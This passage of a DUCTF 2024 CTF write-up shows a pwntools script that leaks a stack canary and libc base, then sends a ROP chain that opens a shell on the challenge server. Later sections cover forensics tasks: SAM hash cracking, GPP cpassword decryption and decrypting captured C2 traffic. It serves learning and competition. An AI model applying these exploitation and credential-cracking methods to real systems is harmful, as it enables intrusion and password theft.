+  <span style="color:var(--astro-code-token-function)">init(param_1)</span>;
+  <span style="color:var(--astro-code-token-keyword)">while</span>( <span style="color:var(--astro-code-token-constant)">true</span> ) {
+    <span style="color:var(--astro-code-token-keyword)">while</span>( <span style="color:var(--astro-code-token-constant)">true</span> ) {
+      iVar1 <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-function)">menu()</span>;
+      <span style="color:var(--astro-code-token-keyword)">if</span> (iVar1 <span style="color:var(--astro-code-token-keyword)">!=</span> <span style="color:var(--astro-code-token-constant)">1</span>) <span style="color:var(--astro-code-token-keyword)">break</span>;
+      <span style="color:var(--astro-code-token-function)">read(</span><span style="color:var(--astro-code-token-constant)">0</span><span style="color:var(--astro-code-token-punctuation)">,</span><span style="color:var(--astro-code-token-function)">name</span><span style="color:var(--astro-code-token-punctuation)">,</span><span style="color:var(--astro-code-token-keyword)">0x</span><span style="color:var(--astro-code-token-constant)">88</span><span style="color:var(--astro-code-token-function)">)</span>;
+    }
+    <span style="color:var(--astro-code-token-keyword)">if</span> (iVar1 <span style="color:var(--astro-code-token-keyword)">!=</span> <span style="color:var(--astro-code-token-constant)">2</span>) <span style="color:var(--astro-code-token-keyword)">break</span>;
+    <span style="color:var(--astro-code-token-function)">printf(</span><span style="color:var(--astro-code-token-string-expression)">"Hello, </span><span style="color:var(--astro-code-token-constant)">%s</span><span style="color:var(--astro-code-token-string-expression)">\n"</span><span style="color:var(--astro-code-token-punctuation)">,</span><span style="color:var(--astro-code-token-function)">name)</span>;
+  }
+  <span style="color:var(--astro-code-token-keyword)">if</span> (local_10 <span style="color:var(--astro-code-token-keyword)">!=</span> <span style="color:var(--astro-code-token-keyword)">*</span>(<span style="color:var(--astro-code-token-keyword)">long</span> <span style="color:var(--astro-code-token-keyword)">*</span>)(in_FS_OFFSET <span style="color:var(--astro-code-token-keyword)">+</span> <span style="color:var(--astro-code-token-keyword)">0x</span><span style="color:var(--astro-code-token-constant)">28</span>)) {
+<span style="color:var(--astro-code-token-comment)">                    /* WARNING: Subroutine does not return */</span>
+    <span style="color:var(--astro-code-token-function)">__stack_chk_fail()</span>;
+  }
+  <span style="color:var(--astro-code-token-keyword)">return</span> <span style="color:var(--astro-code-token-constant)">0</span>;
+}
+</code></pre>
+<p>Inside the <code>main</code> function, the program uses the <code>menu</code> function either to accept input for <code>name</code> or to print the saved <code>name</code>.</p>
+<p>Here, the <code>name</code> buffer is only <code>name[88]</code>, but the size read by <code>read</code> is <code>0x88</code> (136).</p>
+<p>Because of that, when printing <code>name</code>, you can leak information from the stack by crafting the input so that the NULL byte gets overwritten.</p>
+<p>By abusing this vulnerability to leak the Canary and the base address of libc, you can execute a ROP chain and get a shell.</p>
+<pre class="astro-code" data-language="python" tabindex="0"><code class="language-python"><span style="color:var(--astro-code-token-keyword)">from</span> pwn <span style="color:var(--astro-code-token-keyword)">import</span> <span style="color:var(--astro-code-token-keyword)">*</span>
+
+<span style="color:var(--astro-code-token-comment)"># Set context</span>
+<span style="color:var(--astro-code-token-comment)"># context.log_level = "debug"</span>
+context<span style="color:var(--astro-code-token-punctuation)">.</span>arch <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-string-expression)">"amd64"</span>
+context<span style="color:var(--astro-code-token-punctuation)">.</span>endian <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-string-expression)">"little"</span>
+context<span style="color:var(--astro-code-token-punctuation)">.</span>word_size <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-constant)">64</span>
+
+<span style="color:var(--astro-code-token-comment)"># Set gdb script</span>
+gdbscript <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-keyword)">f</span><span style="color:var(--astro-code-token-string-expression)">"""</span>
+<span style="color:var(--astro-code-token-string-expression)">b *(main+142)</span>
+<span style="color:var(--astro-code-token-string-expression)">continue</span>
+<span style="color:var(--astro-code-token-string-expression)">"""</span>
+
+<span style="color:var(--astro-code-token-comment)"># Set target</span>
+TARGET_PATH <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-string-expression)">"./yawa"</span>
+exe <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-function)">ELF</span><span style="color:var(--astro-code-token-punctuation)">(TARGET_PATH)</span>
+
+<span style="color:var(--astro-code-token-comment)"># Run program</span>
+is_gdb <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-constant)">True</span>
+is_gdb <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-constant)">False</span>
+<span style="color:var(--astro-code-token-keyword)">if</span> is_gdb<span style="color:var(--astro-code-token-punctuation)">:</span>
+    target <span style="color:var(--astro-code-token-keyword)">=</span> gdb<span style="color:var(--astro-code-token-punctuation)">.</span><span style="color:var(--astro-code-token-function)">debug</span><span style="color:var(--astro-code-token-punctuation)">(TARGET_PATH, aslr</span><span style="color:var(--astro-code-token-keyword)">=</span><span style="color:var(--astro-code-token-constant)">False</span><span style="color:var(--astro-code-token-punctuation)">, gdbscript</span><span style="color:var(--astro-code-token-keyword)">=</span><span style="color:var(--astro-code-token-punctuation)">gdbscript)</span>
+<span style="color:var(--astro-code-token-keyword)">else</span><span style="color:var(--astro-code-token-punctuation)">:</span>
+    <span style="color:var(--astro-code-token-comment)"># target = process(TARGET_PATH)</span>
+    target <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-function)">remote</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-string-expression)">"2024.ductf.dev"</span><span style="color:var(--astro-code-token-punctuation)">, </span><span style="color:var(--astro-code-token-constant)">30010</span><span style="color:var(--astro-code-token-punctuation)">)</span>
+
+<span style="color:var(--astro-code-token-comment)"># Canary leak</span>
+target<span style="color:var(--astro-code-token-punctuation)">.</span><span style="color:var(--astro-code-token-function)">recvuntil</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-keyword)">b</span><span style="color:var(--astro-code-token-string-expression)">"&gt; "</span><span style="color:var(--astro-code-token-punctuation)">)</span>
+payload <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-keyword)">b</span><span style="color:var(--astro-code-token-string-expression)">"1"</span>
+target<span style="color:var(--astro-code-token-punctuation)">.</span><span style="color:var(--astro-code-token-function)">sendline</span><span style="color:var(--astro-code-token-punctuation)">(payload)</span>
+target<span style="color:var(--astro-code-token-punctuation)">.</span><span style="color:var(--astro-code-token-function)">sendline</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-keyword)">b</span><span style="color:var(--astro-code-token-string-expression)">"A"</span><span style="color:var(--astro-code-token-keyword)">*</span><span style="color:var(--astro-code-token-constant)">88</span><span style="color:var(--astro-code-token-punctuation)">)</span>
+
+target<span style="color:var(--astro-code-token-punctuation)">.</span><span style="color:var(--astro-code-token-function)">recvuntil</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-keyword)">b</span><span style="color:var(--astro-code-token-string-expression)">"&gt; "</span><span style="color:var(--astro-code-token-punctuation)">)</span>
+payload <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-keyword)">b</span><span style="color:var(--astro-code-token-string-expression)">"2"</span>
+target<span style="color:var(--astro-code-token-punctuation)">.</span><span style="color:var(--astro-code-token-function)">sendline</span><span style="color:var(--astro-code-token-punctuation)">(payload)</span>
+
+r <span style="color:var(--astro-code-token-keyword)">=</span> target<span style="color:var(--astro-code-token-punctuation)">.</span><span style="color:var(--astro-code-token-function)">recvuntil</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-keyword)">b</span><span style="color:var(--astro-code-token-string-expression)">"&gt; "</span><span style="color:var(--astro-code-token-punctuation)">)</span>
+leaked_canary <span style="color:var(--astro-code-token-keyword)">=</span> r<span style="color:var(--astro-code-token-punctuation)">[</span><span style="color:var(--astro-code-token-function)">len</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-string-expression)">"Hello, "</span><span style="color:var(--astro-code-token-punctuation)">)</span><span style="color:var(--astro-code-token-keyword)">+</span><span style="color:var(--astro-code-token-constant)">88</span><span style="color:var(--astro-code-token-keyword)">+</span><span style="color:var(--astro-code-token-constant)">1</span><span style="color:var(--astro-code-token-punctuation)">:</span><span style="color:var(--astro-code-token-function)">len</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-string-expression)">"Hello, "</span><span style="color:var(--astro-code-token-punctuation)">)</span><span style="color:var(--astro-code-token-keyword)">+</span><span style="color:var(--astro-code-token-constant)">88</span><span style="color:var(--astro-code-token-keyword)">+</span><span style="color:var(--astro-code-token-constant)">1</span><span style="color:var(--astro-code-token-keyword)">+</span><span style="color:var(--astro-code-token-constant)">7</span><span style="color:var(--astro-code-token-punctuation)">]</span>
+leaked_canary <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-constant)">int</span><span style="color:var(--astro-code-token-punctuation)">((</span><span style="color:var(--astro-code-token-string-expression)">"0x"</span><span style="color:var(--astro-code-token-punctuation)"> </span><span style="color:var(--astro-code-token-keyword)">+</span><span style="color:var(--astro-code-token-punctuation)"> (leaked_canary[::</span><span style="color:var(--astro-code-token-keyword)">-</span><span style="color:var(--astro-code-token-constant)">1</span><span style="color:var(--astro-code-token-punctuation)">]).</span><span style="color:var(--astro-code-token-function)">hex</span><span style="color:var(--astro-code-token-punctuation)">() </span><span style="color:var(--astro-code-token-keyword)">+</span><span style="color:var(--astro-code-token-punctuation)"> </span><span style="color:var(--astro-code-token-string-expression)">"00"</span><span style="color:var(--astro-code-token-punctuation)">), </span><span style="color:var(--astro-code-token-constant)">16</span><span style="color:var(--astro-code-token-punctuation)">)</span>
+<span style="color:var(--astro-code-token-function)">print</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-function)">hex</span><span style="color:var(--astro-code-token-punctuation)">(leaked_canary))</span>
+
+<span style="color:var(--astro-code-token-comment)"># libc leak</span>
+payload <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-keyword)">b</span><span style="color:var(--astro-code-token-string-expression)">"1"</span>
+target<span style="color:var(--astro-code-token-punctuation)">.</span><span style="color:var(--astro-code-token-function)">sendline</span><span style="color:var(--astro-code-token-punctuation)">(payload)</span>
+target<span style="color:var(--astro-code-token-punctuation)">.</span><span style="color:var(--astro-code-token-function)">sendline</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-keyword)">b</span><span style="color:var(--astro-code-token-string-expression)">"A"</span><span style="color:var(--astro-code-token-keyword)">*</span><span style="color:var(--astro-code-token-constant)">103</span><span style="color:var(--astro-code-token-punctuation)">)</span>
+
+target<span style="color:var(--astro-code-token-punctuation)">.</span><span style="color:var(--astro-code-token-function)">recvuntil</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-keyword)">b</span><span style="color:var(--astro-code-token-string-expression)">"&gt; "</span><span style="color:var(--astro-code-token-punctuation)">)</span>
+payload <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-keyword)">b</span><span style="color:var(--astro-code-token-string-expression)">"2"</span>
+target<span style="color:var(--astro-code-token-punctuation)">.</span><span style="color:var(--astro-code-token-function)">sendline</span><span style="color:var(--astro-code-token-punctuation)">(payload)</span>
+
+r <span style="color:var(--astro-code-token-keyword)">=</span> target<span style="color:var(--astro-code-token-punctuation)">.</span><span style="color:var(--astro-code-token-function)">recvuntil</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-keyword)">b</span><span style="color:var(--astro-code-token-string-expression)">"&gt; "</span><span style="color:var(--astro-code-token-punctuation)">)</span>
+libc_start_main_ret <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-string-expression)">"0x"</span> <span style="color:var(--astro-code-token-keyword)">+</span> (r<span style="color:var(--astro-code-token-punctuation)">[</span><span style="color:var(--astro-code-token-function)">len</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-string-expression)">"Hello, "</span><span style="color:var(--astro-code-token-punctuation)">)</span><span style="color:var(--astro-code-token-keyword)">+</span><span style="color:var(--astro-code-token-constant)">103</span><span style="color:var(--astro-code-token-keyword)">+</span><span style="color:var(--astro-code-token-constant)">1</span><span style="color:var(--astro-code-token-punctuation)">:</span><span style="color:var(--astro-code-token-function)">len</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-string-expression)">"Hello, "</span><span style="color:var(--astro-code-token-punctuation)">)</span><span style="color:var(--astro-code-token-keyword)">+</span><span style="color:var(--astro-code-token-constant)">103</span><span style="color:var(--astro-code-token-keyword)">+</span><span style="color:var(--astro-code-token-constant)">1</span><span style="color:var(--astro-code-token-keyword)">+</span><span style="color:var(--astro-code-token-constant)">6</span><span style="color:var(--astro-code-token-punctuation)">]</span>[<span style="color:var(--astro-code-token-punctuation)">::</span><span style="color:var(--astro-code-token-keyword)">-</span><span style="color:var(--astro-code-token-constant)">1</span>])<span style="color:var(--astro-code-token-punctuation)">.</span><span style="color:var(--astro-code-token-function)">hex</span><span style="color:var(--astro-code-token-punctuation)">()</span>
+libc_start_main_ret <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-constant)">int</span><span style="color:var(--astro-code-token-punctuation)">(libc_start_main_ret,</span><span style="color:var(--astro-code-token-constant)">16</span><span style="color:var(--astro-code-token-punctuation)">)</span>
+<span style="color:var(--astro-code-token-function)">print</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-function)">hex</span><span style="color:var(--astro-code-token-punctuation)">(libc_start_main_ret))</span>
+
+<span style="color:var(--astro-code-token-comment)"># Create payload(libc6_2.35-0ubuntu3.6_amd64)</span>
+libc_base <span style="color:var(--astro-code-token-keyword)">=</span> libc_start_main_ret <span style="color:var(--astro-code-token-keyword)">-</span> <span style="color:var(--astro-code-token-keyword)">0x</span><span style="color:var(--astro-code-token-constant)">29d90</span>
+libc_system <span style="color:var(--astro-code-token-keyword)">=</span> libc_base <span style="color:var(--astro-code-token-keyword)">+</span> <span style="color:var(--astro-code-token-keyword)">0x</span><span style="color:var(--astro-code-token-constant)">50d70</span>
+binsh <span style="color:var(--astro-code-token-keyword)">=</span> libc_base <span style="color:var(--astro-code-token-keyword)">+</span> <span style="color:var(--astro-code-token-keyword)">0x</span><span style="color:var(--astro-code-token-constant)">1d8678</span>
+pop_rdi <span style="color:var(--astro-code-token-keyword)">=</span> libc_base <span style="color:var(--astro-code-token-keyword)">+</span> <span style="color:var(--astro-code-token-keyword)">0x</span><span style="color:var(--astro-code-token-constant)">1bbea1</span>
+ret <span style="color:var(--astro-code-token-keyword)">=</span> libc_base <span style="color:var(--astro-code-token-keyword)">+</span> <span style="color:var(--astro-code-token-keyword)">0x</span><span style="color:var(--astro-code-token-constant)">1bc065</span>
+
+<span style="color:var(--astro-code-token-comment)"># Exploit</span>
+payload <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-keyword)">b</span><span style="color:var(--astro-code-token-string-expression)">"1"</span>
+target<span style="color:var(--astro-code-token-punctuation)">.</span><span style="color:var(--astro-code-token-function)">sendline</span><span style="color:var(--astro-code-token-punctuation)">(payload)</span>
+payload <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-keyword)">b</span><span style="color:var(--astro-code-token-string-expression)">"\x00"</span><span style="color:var(--astro-code-token-keyword)">*</span><span style="color:var(--astro-code-token-constant)">88</span> <span style="color:var(--astro-code-token-keyword)">+</span> <span style="color:var(--astro-code-token-function)">p64</span><span style="color:var(--astro-code-token-punctuation)">(leaked_canary)</span> <span style="color:var(--astro-code-token-keyword)">+</span> <span style="color:var(--astro-code-token-keyword)">b</span><span style="color:var(--astro-code-token-string-expression)">"B"</span><span style="color:var(--astro-code-token-keyword)">*</span><span style="color:var(--astro-code-token-constant)">8</span> <span style="color:var(--astro-code-token-keyword)">+</span> <span style="color:var(--astro-code-token-function)">p64</span><span style="color:var(--astro-code-token-punctuation)">(ret)</span> <span style="color:var(--astro-code-token-keyword)">+</span> <span style="color:var(--astro-code-token-function)">p64</span><span style="color:var(--astro-code-token-punctuation)">(pop_rdi)</span> <span style="color:var(--astro-code-token-keyword)">+</span> <span style="color:var(--astro-code-token-function)">p64</span><span style="color:var(--astro-code-token-punctuation)">(binsh)</span> <span style="color:var(--astro-code-token-keyword)">+</span> <span style="color:var(--astro-code-token-function)">p64</span><span style="color:var(--astro-code-token-punctuation)">(libc_system)</span>
+target<span style="color:var(--astro-code-token-punctuation)">.</span><span style="color:var(--astro-code-token-function)">sendline</span><span style="color:var(--astro-code-token-punctuation)">(payload)</span>
+
+target<span style="color:var(--astro-code-token-punctuation)">.</span><span style="color:var(--astro-code-token-function)">recvuntil</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-keyword)">b</span><span style="color:var(--astro-code-token-string-expression)">"&gt; "</span><span style="color:var(--astro-code-token-punctuation)">)</span>
+payload <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-keyword)">b</span><span style="color:var(--astro-code-token-string-expression)">"3"</span>
+target<span style="color:var(--astro-code-token-punctuation)">.</span><span style="color:var(--astro-code-token-function)">sendline</span><span style="color:var(--astro-code-token-punctuation)">(payload)</span>
+
+<span style="color:var(--astro-code-token-comment)"># Finish exploit</span>
+target<span style="color:var(--astro-code-token-punctuation)">.</span><span style="color:var(--astro-code-token-function)">interactive</span><span style="color:var(--astro-code-token-punctuation)">()</span>
+target<span style="color:var(--astro-code-token-punctuation)">.</span><span style="color:var(--astro-code-token-function)">clean</span><span style="color:var(--astro-code-token-punctuation)">()</span>
+</code></pre>
+<p>I was able to get the flag by running the solver above.</p>
+<p><img src="/media/2024-07-06-ctf-ductf-2024/image-20240706210155860.png" alt="image-20240706210155860"></p>
+<h2 id="babys-first-forensicsforensic">Baby's First Forensics(Forensic)</h2>
+<blockquote>
+<p>They've been trying to breach our infrastructure all morning! They're trying to get more info on our covert kangaroos! We need your help, we've captured some traffic of them attacking us, can you tell us what tool they were using and its version?</p>
+<p>NOTE: Wrap your answer in the DUCTF{}, e.g. DUCTF{nmap_7.25}</p>
+</blockquote>
+<p>You can identify the attack tool just by looking at an arbitrary received packet in the packet capture.</p>
+<p><code>DUCTF{Nikto_2.1.6}</code> was the correct flag.</p>
+<h2 id="sam-i-amforensic">SAM I AM(Forensic)</h2>
+<blockquote>
+<p>The attacker managed to gain Domain Admin on our rebels Domain Controller! Looks like they managed to log on with an account using WMI and dumped some files.</p>
+<p>Can you reproduce how they got the Administrator's Password with the artifacts provided?</p>
+<p>Place the Administrator Account's Password in DUCTF{}, e.g. DUCTF{password123!}</p>
+</blockquote>
+<p>As the title suggests, this was a SAM hash cracking challenge.</p>
+<p>I dumped the hashes with impacket.</p>
+<p><img src="/media/2024-07-06-ctf-ductf-2024/image-20240707103615602.png" alt="image-20240707103615602"></p>
+<p>By cracking them with Hashcat, I identified <code>DUCTF{!checkerboard1}</code> as the flag.</p>
+<p><img src="/media/2024-07-06-ctf-ductf-2024/image-20240707104045294.png" alt="image-20240707104045294"></p>
+<h2 id="bad-policiesforensic">Bad Policies(Forensic)</h2>
+<blockquote>
+<p>Looks like the attacker managed to access the rebels Domain Controller.</p>
+<p>Can you figure out how they got access after pulling these artifacts from one of our Outpost machines?</p>
+</blockquote>
+<p>The challenge provides dumped Group Policy settings and similar artifacts.</p>
+<p>I used Registry.Pol Viewer and reviewed the <code>.pol</code> contents, but I couldn't find anything suspicious.</p>
+<p>Reference: <a href="https://sdmsoftware.com/389932-gpo-freeware-downloads/registry-pol-viewer-utility/">Registry.Pol Viewer Utility - SDM Software</a></p>
+<p><img src="/media/2024-07-06-ctf-ductf-2024/image-20240707104630760.png" alt="image-20240707104630760"></p>
+<p>However, I noticed that <code>cpassword</code> was embedded in <code>Groups.xml</code>.</p>
+<p><img src="/media/2024-07-06-ctf-ductf-2024/image-20240707110942775.png" alt="image-20240707110942775"></p>
+<p>A currently known vulnerability allows <code>cpassword</code> to be cracked.</p>
+<p>Reference: <a href="https://support.microsoft.com/ja-jp/topic/-ms14-025-%E3%82%B0%E3%83%AB%E3%83%BC%E3%83%97-%E3%83%9D%E3%83%AA%E3%82%B7%E3%83%BC%E5%9F%BA%E6%9C%AC%E8%A8%AD%E5%AE%9A%E3%81%AE%E8%84%86%E5%BC%B1%E6%80%A7%E3%81%AB%E3%82%88%E3%82%8A-%E7%89%B9%E6%A8%A9%E3%81%8C%E6%98%87%E6%A0%BC%E3%81%95%E3%82%8C%E3%82%8B-2014-%E5%B9%B4-5-%E6%9C%88-13-%E6%97%A5-60734e15-af79-26ca-ea53-8cd617073c30">[MS14-025] A vulnerability in Group Policy Preferences could allow elevation of privilege (May 13, 2014) - Microsoft Support</a></p>
+<p>So I used the following cracking tool to recover the password from <code>cpassword</code>, which let me identify the correct flag.</p>
+<p>Reference: <a href="https://github.com/t0thkr1s/gpp-decrypt">GitHub - t0thkr1s/gpp-decrypt: Tool to parse the Group Policy Preferences XML file which extracts the username and decrypts the cpassword attribute.</a></p>
+<p><img src="/media/2024-07-06-ctf-ductf-2024/image-20240707110911021.png" alt="image-20240707110911021"></p>
+<h2 id="emuc2forensic">emuc2(Forensic)</h2>
+<blockquote>
+<p>As all good nation states, we have our own malware and C2 for offensive operations. But someone has got the source code and is using it against us! Here's a capture of traffic we found on one of our laptops...</p>
+</blockquote>
+<p>The challenge provides the following key log file and pcap as artifacts.</p>
+<pre class="astro-code" data-language="bash" tabindex="0"><code class="language-bash"><span style="color:var(--astro-code-token-function)">SERVER_HANDSHAKE_TRAFFIC_SECRET</span> <span style="color:var(--astro-code-token-string)">96c6bfed6964bf670d10173aeace529145757694708aa9eb6cf66adddd11843a</span> <span style="color:var(--astro-code-token-string)">1bfc9a265e4ecfc52c64405ec2364a75bcb391c05d2da07fea71aa378dc6f1a4</span>
+<span style="color:var(--astro-code-token-function)">EXPORTER_SECRET</span> <span style="color:var(--astro-code-token-string)">96c6bfed6964bf670d10173aeace529145757694708aa9eb6cf66adddd11843a</span> <span style="color:var(--astro-code-token-string)">c4728fd867102154b3797992d8517769fd2930c1322c19e05587c1d0323d1094</span>
+<span style="color:var(--astro-code-token-function)">SERVER_TRAFFIC_SECRET_0</span> <span style="color:var(--astro-code-token-string)">96c6bfed6964bf670d10173aeace529145757694708aa9eb6cf66adddd11843a</span> <span style="color:var(--astro-code-token-string)">31b5fa2f3b7129505d312a2a3ecf8fabc0e84f450bd4e7a79b9a423849b2b47a</span>
+<span style="color:var(--astro-code-token-function)">CLIENT_HANDSHAKE_TRAFFIC_SECRET</span> <span style="color:var(--astro-code-token-string)">96c6bfed6964bf670d10173aeace529145757694708aa9eb6cf66adddd11843a</span> <span style="color:var(--astro-code-token-string)">ddb7df3d1a327bfba9b9e060baedbc1f3e9edfb5deaec8177adc94ea6c778043</span>
+<span style="color:var(--astro-code-token-function)">CLIENT_TRAFFIC_SECRET_0</span> <span style="color:var(--astro-code-token-string)">96c6bfed6964bf670d10173aeace529145757694708aa9eb6cf66adddd11843a</span> <span style="color:var(--astro-code-token-string)">48e788cf9dde473ce9f326aa272b4784bad59c645da5fe91e0c09a9922cdb767</span>
+<span style="color:var(--astro-code-token-function)">SERVER_HANDSHAKE_TRAFFIC_SECRET</span> <span style="color:var(--astro-code-token-string)">6584a37b45e90e7a9f14c89eddb16f75f1c75ef5af262dce780202311b12dafa</span> <span style="color:var(--astro-code-token-string)">2cbc2292df70c2e36fcae22de273d76024c770fc5b46d852adb860313dabcf99</span>
+<span style="color:var(--astro-code-token-function)">EXPORTER_SECRET</span> <span style="color:var(--astro-code-token-string)">6584a37b45e90e7a9f14c89eddb16f75f1c75ef5af262dce780202311b12dafa</span> <span style="color:var(--astro-code-token-string)">af842c754fe7f0109983a0705e85af1051fadbfa962fedc84c7c6cb17fd109f4</span>
+<span style="color:var(--astro-code-token-function)">SERVER_TRAFFIC_SECRET_0</span> <span style="color:var(--astro-code-token-string)">6584a37b45e90e7a9f14c89eddb16f75f1c75ef5af262dce780202311b12dafa</span> <span style="color:var(--astro-code-token-string)">fcb56de1d6c17cca7791807b03cf662e3730e9f9143fd8327ec4bc7517995f77</span>
+<span style="color:var(--astro-code-token-function)">CLIENT_HANDSHAKE_TRAFFIC_SECRET</span> <span style="color:var(--astro-code-token-string)">6584a37b45e90e7a9f14c89eddb16f75f1c75ef5af262dce780202311b12dafa</span> <span style="color:var(--astro-code-token-string)">10442cc2c1f110bdce7c58a37a89b6d8775c077d601f1ae782d1552cb16cda47</span>
+<span style="color:var(--astro-code-token-function)">CLIENT_TRAFFIC_SECRET_0</span> <span style="color:var(--astro-code-token-string)">6584a37b45e90e7a9f14c89eddb16f75f1c75ef5af262dce780202311b12dafa</span> <span style="color:var(--astro-code-token-string)">d9bd97f3b6d6632f367878cdd8b0ff38d8590fcb9ebee42fa9954331bb8d4c42</span>
+<span style="color:var(--astro-code-token-function)">SERVER_HANDSHAKE_TRAFFIC_SECRET</span> <span style="color:var(--astro-code-token-string)">653a112cd0bd681fd9803186918028b40d1d914cd2b5b6b87b3d7daf4f4948cf</span> <span style="color:var(--astro-code-token-string)">d5771d32ad0b1422eb3335414349835a98e875874cec846d1e8737d8e1583d59</span>
+<span style="color:var(--astro-code-token-function)">EXPORTER_SECRET</span> <span style="color:var(--astro-code-token-string)">653a112cd0bd681fd9803186918028b40d1d914cd2b5b6b87b3d7daf4f4948cf</span> <span style="color:var(--astro-code-token-string)">83a0fffcd8e4795932adf8c6ae8e1aebc02c1b373d218164e0b92605ea47fd64</span>
+<span style="color:var(--astro-code-token-function)">SERVER_TRAFFIC_SECRET_0</span> <span style="color:var(--astro-code-token-string)">653a112cd0bd681fd9803186918028b40d1d914cd2b5b6b87b3d7daf4f4948cf</span> <span style="color:var(--astro-code-token-string)">00e2ca1b2581d8fd93b5c88e6a5fccb45f7e166b91c3660c9324c4ac2d317c2d</span>
+<span style="color:var(--astro-code-token-function)">CLIENT_HANDSHAKE_TRAFFIC_SECRET</span> <span style="color:var(--astro-code-token-string)">653a112cd0bd681fd9803186918028b40d1d914cd2b5b6b87b3d7daf4f4948cf</span> <span style="color:var(--astro-code-token-string)">c26cbaa800392054e5f99320da96d7d45d3217f5bf579dd98d9fbf134797e33a</span>
+<span style="color:var(--astro-code-token-function)">CLIENT_TRAFFIC_SECRET_0</span> <span style="color:var(--astro-code-token-string)">653a112cd0bd681fd9803186918028b40d1d914cd2b5b6b87b3d7daf4f4948cf</span> <span style="color:var(--astro-code-token-string)">41f038a84afa86698bdcb315d3e4bbec97f97d3fb21c18ee90ff3ec8fec4fa1c</span>
+<span style="color:var(--astro-code-token-function)">SERVER_HANDSHAKE_TRAFFIC_SECRET</span> <span style="color:var(--astro-code-token-string)">c99c34eedc9d76a76c8d114d8c199831901dfb423644bcb05fb2bdc7e0d99061</span> <span style="color:var(--astro-code-token-string)">e57fac6e9ee5679b5cc73caa8e03fac485b9b8c52b8d0230a29b3e47620df925</span>
+<span style="color:var(--astro-code-token-function)">EXPORTER_SECRET</span> <span style="color:var(--astro-code-token-string)">c99c34eedc9d76a76c8d114d8c199831901dfb423644bcb05fb2bdc7e0d99061</span> <span style="color:var(--astro-code-token-string)">8280482a484454c4924299d37dfeb00d6a4244056fa4117126e3848b320df11e</span>
+<span style="color:var(--astro-code-token-function)">SERVER_TRAFFIC_SECRET_0</span> <span style="color:var(--astro-code-token-string)">c99c34eedc9d76a76c8d114d8c199831901dfb423644bcb05fb2bdc7e0d99061</span> <span style="color:var(--astro-code-token-string)">d66450efcfaa5d296ee1ec40077ce5e362fb359c4ba62625ffa558f6f90b7fdb</span>
+<span style="color:var(--astro-code-token-function)">CLIENT_HANDSHAKE_TRAFFIC_SECRET</span> <span style="color:var(--astro-code-token-string)">c99c34eedc9d76a76c8d114d8c199831901dfb423644bcb05fb2bdc7e0d99061</span> <span style="color:var(--astro-code-token-string)">39505a4dbda2a26f892bacc83cbd72c62e2e20496c8716246047b3b2f1e57321</span>
+<span style="color:var(--astro-code-token-function)">CLIENT_TRAFFIC_SECRET_0</span> <span style="color:var(--astro-code-token-string)">c99c34eedc9d76a76c8d114d8c199831901dfb423644bcb05fb2bdc7e0d99061</span> <span style="color:var(--astro-code-token-string)">b2f4e1750aaee0b5a948f5c186db239df53b9869f0c3922c70a9e84e983d6b7a</span>
+</code></pre>
+<p>For now, I set this key log file in Wireshark as a TLS master secret log.</p>
+<p><img src="/media/2024-07-06-ctf-ductf-2024/image-20240707144447987.png" alt="image-20240707144447987"></p>
+<p>This lets us decrypt the TLS packets, so I started looking through the contents.</p>
+<p><img src="/media/2024-07-06-ctf-ductf-2024/image-20240707134524815.png" alt="image-20240707134524815"></p>
+<p><img src="/media/2024-07-06-ctf-ductf-2024/image-20240707135209625.png" alt="image-20240707135209625"></p>
+<p><img src="/media/2024-07-06-ctf-ductf-2024/image-20240707135304298.png" alt="image-20240707135304298"></p>
+<p>After analyzing the packets, I found that this C2 server collects the device's environment variables and uploads them as files to <code>/api/env</code>.</p>
+<p>Also, I eventually found that I could log in to the server running as the C2 service with the following credentials.</p>
+<p><img src="/media/2024-07-06-ctf-ductf-2024/image-20240707140002897.png" alt="image-20240707140002897"></p>
+<p>However, although I could log in, these credentials still did not allow me to display the flag.</p>
